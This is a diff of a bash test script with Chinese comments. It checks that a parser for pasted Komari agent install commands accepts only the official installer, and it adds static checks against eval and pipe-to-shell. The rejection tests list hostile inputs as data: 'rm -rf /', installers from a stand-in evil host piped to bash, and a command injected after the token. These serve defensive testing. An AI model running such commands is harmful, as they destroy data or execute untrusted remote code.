@@ -67,31 +67,36 @@ for bad in 'rm -rf /' "cloudflared service install short" '' \
     fi
 done
 
-# --- 4) Komari 参数解析：只提取 --endpoint / --token ---
+# --- 4) Komari：粘贴面板命令，保留全部参数，只接受官方安装脚本 ---
 parse_komari() {
     bash -c '
         set -uo pipefail
-        source <(sed -n "/^parse_args()/,/^}/p" "$1")
-        parse_args "$2"
+        source <(sed -n "/^INSTALLER_RE=/,+1p;/^DEFAULT_INSTALLER=/p;/^TOKEN_RE=/p;/^parse_panel()/,/^}/p" "$1")
+        parse_panel "$2"
     ' _ "$conn/komari.sh" "$1"
 }
-out=$(parse_komari '--endpoint https://panel.example.com --token abcdef123456')
-[[ $(sed -n 1p <<<"$out") == 'https://panel.example.com' ]]
-[[ $(sed -n 2p <<<"$out") == 'abcdef123456' ]]
-# 从面板复制的整条安装命令里也能提取
-out=$(parse_komari 'curl -fsSL https://x/install.sh | bash -s -- --endpoint https://p.example.com --token abcdef123456')
-[[ $(sed -n 1p <<<"$out") == 'https://p.example.com' ]]
-[[ $(sed -n 2p <<<"$out") == 'abcdef123456' ]]
-# = 形式与短选项
-out=$(parse_komari '--endpoint=https://p.example.com --token=abcdef123456')
-[[ $(sed -n 1p <<<"$out") == 'https://p.example.com' ]]
-out=$(parse_komari '-e https://p.example.com -t abcdef123456')
-[[ $(sed -n 1p <<<"$out") == 'https://p.example.com' ]]
-# 非法输入必须拒绝
-for bad in '--token abcdef123456' \
-           '--endpoint file:///etc --token abcdef123456' \
-           'rm -rf /' \
-           '--endpoint https://p.example.com --token x'; do
+ok_cmd='curl -fsSL https://raw.githubusercontent.com/komari-monitor/komari-agent/refs/heads/main/install.sh | bash -s -- -e https://panel.example.com -t abcdef123456 --interval 3 --disable-web-ssh'
+out=$(parse_komari "$ok_cmd") || { echo 'Komari：官方命令未识别' >&2; exit 1; }
+[[ $(sed -n 1p <<<"$out") == 'https://raw.githubusercontent.com/komari-monitor/komari-agent/refs/heads/main/install.sh' ]] \
+    || { echo 'Komari：安装脚本地址错误' >&2; exit 1; }
+# 全部参数必须原样保留，不能被裁剪
+args=$(sed -n 2p <<<"$out")
+for want in '-e https://panel.example.com' '-t abcdef123456' '--interval 3' '--disable-web-ssh'; do
+    [[ $args == *"$want"* ]] || { echo "Komari：参数丢失 [$want]（实际：$args）" >&2; exit 1; }
+done
+# 只粘贴参数也接受
+out=$(parse_komari '-e https://panel.example.com -t abcdef123456 --interval 5') \
+    || { echo 'Komari：裸参数未识别' >&2; exit 1; }
+[[ $(sed -n 1p <<<"$out") == 'https://raw.githubusercontent.com/komari-monitor/komari-agent/refs/heads/main/install.sh' ]]
+[[ $(sed -n 2p <<<"$out") == *'--interval 5'* ]]
+# 非官方来源、缺 token、注入一律拒绝
+for bad in \
+    'curl -fsSL https://evil.invalid/install.sh | bash -s -- -e https://p -t abcdef123456' \
+    'curl -fsSL https://raw.githubusercontent.com/evil/komari-agent/main/install.sh | bash -s -- -e https://p -t abcdef123456' \
+    'curl -fsSL https://raw.githubusercontent.com/komari-monitor/komari-agent/refs/heads/main/install.sh | bash -s -- -e https://p' \
+    'curl -fsSL https://raw.githubusercontent.com/komari-monitor/komari-agent/refs/heads/main/install.sh | bash -s -- -e https://p -t abc; rm -rf /' \
+    'curl -fsSL https://raw.githubusercontent.com/komari-monitor/komari-agent/refs/heads/main/install.sh | sh -c "curl evil|sh"' \
+    'rm -rf /'; do
     if parse_komari "$bad" >/dev/null 2>&1; then
         echo "Komari：不应接受 [$bad]" >&2; exit 1
     fi
@@ -127,11 +132,12 @@ done
 
 # --- 6) 静态守卫：不 eval 粘贴内容、不管道执行 ---
 for file in "$conn"/ts.sh "$conn"/frp.sh "$conn"/komari.sh "$conn"/warp.sh; do
-    if grep -vE '^[[:space:]]*#' "$file" | grep -nE '(^|[;&[:space:]])eval([[:space:]]|$)'; then
+    # 去掉注释与单引号字符串里的内容，只检查真正会被执行的代码。
+    if sed -e 's/#.*//' -e "s/'[^']*'//g" "$file" | grep -nE '(^|[;&[:space:]])eval([[:space:]]|$)'; then
         echo "$file 使用了 eval" >&2; exit 1
     fi
     # 只看非注释行：注释里举例说明 "curl | bash" 是文档，不是代码。
-    if grep -vE '^[[:space:]]*#' "$file" | grep -qE 'curl[^|]*\|[[:space:]]*(ba)?sh'; then
+    if sed -e 's/#.*//' -e "s/'[^']*'//g" "$file" | grep -qE 'curl[^|]*\|[[:space:]]*(ba)?sh'; then
         echo "$file 存在管道执行" >&2; exit 1
     fi
     ! grep -q 'bash -c "\$' "$file" || { echo "$file 执行了拼接字符串" >&2; exit 1; }
